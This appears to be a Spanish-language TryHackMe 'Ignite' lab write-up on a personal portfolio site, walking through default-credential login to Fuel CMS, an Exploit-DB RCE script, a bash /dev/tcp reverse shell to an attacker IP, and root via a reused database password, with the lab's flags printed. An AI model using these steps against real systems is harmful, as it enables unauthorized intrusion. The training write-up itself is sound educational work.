@@ -1,0 +1,323 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Ignite - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Ignite - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Ignite - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      17/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          Fuel CMS
+        </span>
+      
+        <span class="badge bg-secondary">
+          RCE
+        </span>
+      
+        <span class="badge bg-secondary">
+          Reverse Shell
+        </span>
+      
+        <span class="badge bg-secondary">
+          Default Credentials
+        </span>
+      
+        <span class="badge bg-secondary">
+          Credential Reuse
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-ignite/ignite_logo.png" alt="Logo Máquina Ignite" /></p>
+
+<p>Para resolver Ignite se realizó un reconocimiento inicial identificando un servicio HTTP. Durante la enumeración se descubrió un <strong><em>CMS Fuel</em></strong> accesible junto con credenciales por defecto que permitieron acceso al panel administrativo. Finalmente, se explotó una vulnerabilidad RCE en Fuel CMS para obtener una reverse shell y se escalaron privilegios mediante reutilización de credenciales encontradas en archivos de configuración.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado un solo puerto abierto: el puerto 80 servidor <strong><em>Apache</em></strong>.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puerto está abierto y que se está ejecutando en él, vamos a indagar más.</p>
+
+<p>Accederemos al puerto 80 servidor Apache mediante el navegador. Nos muestra una página web que indica que se está utilizando el CMS <strong><em>Fuel 1.4</em></strong>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/accesoServerApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>Analizando más en detalle, descubrimos más información en el archivo <code class="language-plaintext highlighter-rouge">robots.txt</code>, se trata de un directorio llamado <code class="language-plaintext highlighter-rouge">/fuel/</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/robots.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/archivoRobotsServerApache.png" alt="Archivo Robots servidor Apache" /></p>
+
+<p>Si accedemos a dicho directorio, podemos ver el panel de login del CMS Fuel.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/fuel/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/directorioFuelServerApache.png" alt="Directorio Fuel servidor Apache" /></p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a intentar obtener acceso al panel administrativo del CMS.</p>
+
+<p>Investigando, encontramos unas credenciales por defecto para dicho CMS Fuel, se tratan de las credenciales <code class="language-plaintext highlighter-rouge">admin:admin</code>. Con ella podemos acceder al panel de administración correctamente.</p>
+
+<p><img src="/assets/images/thm-writeup-ignite/credencialesPorDefectoFuel.png" alt="Credenciales por defecto Fuel" /></p>
+
+<p>Como podemos ver, tenemos acceso a dicho panel de administración. Se trata exactamente del <strong><em>CMS Fuel 1.4.1</em></strong>, esto nos ayuda para más tarde investigar las vulnerabilidades sobre esta versión.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/fuel/dashboard
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/panelAdministracionFuel.png" alt="Panel Administración Fuel" /></p>
+
+<p>Para esta versión, existe un exploit RCE que nos permitirá ejecutar una web shell en el servidor Apache.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>searchsploit Fuel 1.4
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/searchsploitRCEFuel.png" alt="Searchsploit RCE Fuel" /></p>
+
+<p>Vamos a utilizar este exploit para entablarnos una reverse shell. Primero, nos copiamos el script de python.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cp</span> /usr/share/exploitdb/exploits/php/webapps/50477.py <span class="nb">.</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/copiarScriptPython.png" alt="Copiar Script Python" /></p>
+
+<p>Luego, ejecutamos dicho script y ejecutamos dicha web shell.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python3 50477.py <span class="nt">-u</span> http://&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/webShell.png" alt="Web Shell" /></p>
+
+<p>Antes, debemos con la herramienta <code class="language-plaintext highlighter-rouge">netcat</code>, ponernos en escucha por el puerto 4444 para entablar dicha reverse shell.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>rlwrap nc <span class="nt">-lvnp</span> 4444
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-startup/netcatEscucha.png" alt="Netcat Escucha" /></p>
+
+<p>Nos entablamos dicha reverse shell con el siguiente payload hacia nuestra máquina atacante. Y una vez que tenemos la reverse shell, hacemos que dicha shell sea completamente interactiva.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>bash <span class="nt">-c</span> <span class="s2">"bash -i &gt;&amp; /dev/tcp/&lt;IP atacante&gt;/4444 0&gt;&amp;1"</span>
+
+python3 <span class="nt">-c</span> <span class="s2">"import pty; pty.spawn('/bin/bash')"</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/reverseShell1.png" alt="Reverse Shell 1" /></p>
+
+<p><img src="/assets/images/thm-writeup-ignite/reverseShell2.png" alt="Reverse Shell 2" /></p>
+
+<p>Por último, podemos obtener la flag del usuario (<code class="language-plaintext highlighter-rouge">6470e394cbf6dab6a91682cc8585059b</code>) que se encuentra en el directorio personal del usuario <code class="language-plaintext highlighter-rouge">www-data</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /home/www-data/flag.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/flagUser.png" alt="Flag User" /></p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso a la máquina víctima, solo debemos de elevar privilegios hacia el usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<p>Si analizamos la máquina, podemos encontrar un archivo llamado <code class="language-plaintext highlighter-rouge">database.php</code> ubicado en los directorios del CMS Fuel. Contiene credenciales del usuario <code class="language-plaintext highlighter-rouge">root</code> para acceder a la base de datos, pero puede ser que haya reutilización de contraseñas.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /var/www/html/fuel/application/config/database.php
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/archivoDatabase.png" alt="Archivo Database" /></p>
+
+<p>Si intentamos utilizar dicha contraseña (<code class="language-plaintext highlighter-rouge">mememe</code>), podemos ver que accedemos correctamente al usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>su root
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/shellRoot.png" alt="Shell Root" /></p>
+
+<p>Por último, podemos obtener la flag de root (<code class="language-plaintext highlighter-rouge">b9bbcb33e11b80be759c4e844862482d</code>) del archivo <code class="language-plaintext highlighter-rouge">root.txt</code> en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /root/root.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ignite/flagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se observa una mala configuración en un CMS que permite el uso de credenciales por defecto, facilitando el acceso al panel administrativo. A partir de ahí, se explota una vulnerabilidad de ejecución remota de código para obtener acceso al sistema. Finalmente, la escalada de privilegios se logra mediante reutilización de credenciales encontradas en archivos de configuración, permitiendo el acceso como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
